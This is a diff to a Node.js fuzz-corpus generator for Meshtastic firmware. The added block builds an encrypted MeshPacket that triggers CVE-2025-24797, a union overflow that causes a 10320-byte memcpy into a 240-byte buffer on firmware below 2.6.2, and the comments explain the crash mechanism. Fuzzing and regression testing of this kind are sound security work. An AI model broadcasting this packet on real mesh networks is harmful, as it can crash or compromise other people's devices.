@@ -2,6 +2,7 @@
 // Each entry = a serialized meshtastic.MeshPacket (what the fuzzer feeds the
 // Router). Usage: node gen_attack_corpus.mjs [outdir]   (default /tmp/corpus)
 import { writeFileSync, mkdirSync } from "node:fs";
+import { createCipheriv } from "node:crypto";
 import { join } from "node:path";
 import { createRequire } from "node:module";
 import { fileURLToPath } from "node:url";
@@ -76,4 +77,26 @@ for (const [name, obj] of Object.entries(cases)) {
   const bytes = MeshPacket.encode(MeshPacket.create(obj)).finish();
   writeFileSync(join(out, name + ".bin"), bytes);
   console.log(name, bytes.length, "B");
+}
+
+// 6) CVE-2025-24797 — the union overflow. ENCRYPTED variant: decrypts fine with
+// the default LongFast key, then pb_decode writes Data.portnum into the union
+// (overlapping encrypted.size) and FAILS on the stray 0xFF. which_payload_variant
+// stays encrypted_tag -> rebroadcast memcpy(radioBuffer.payload, bytes, 10320)
+// into a 240-byte buffer. Vulnerable: fw < 2.6.2 (fixed by dc100e4d3).
+// Plaintext = Data{portnum=10320} (08 90 51) + 0xFF; one AES block, so CTR
+// counter-width differences don't matter. Nonce = id(u64 LE)‖from(u32 LE).
+{
+  const from = UNKNOWN, id = 0x1000;
+  const key = Buffer.from("d4f1bb3a20290759f0bcffabcf4e6901", "hex"); // defaultpsk (idx 1)
+  const nonce = Buffer.alloc(16);
+  nonce.writeBigUInt64LE(BigInt(id), 0);
+  nonce.writeUInt32LE(from >>> 0, 8);
+  const plain = Buffer.from([0x08, 0x90, 0x51, 0xff]); // portnum=10320, stray byte
+  const ct = createCipheriv("aes-128-ctr", key, nonce).update(plain);
+  const bytes = MeshPacket.encode(MeshPacket.create({
+    to: BROADCAST, from, id, channel: 8, hop_limit: 3, hop_start: 3, encrypted: ct,
+  })).finish();
+  writeFileSync(join(out, "attack-union-overflow.bin"), bytes);
+  console.log("attack-union-overflow", bytes.length, "B");
 }
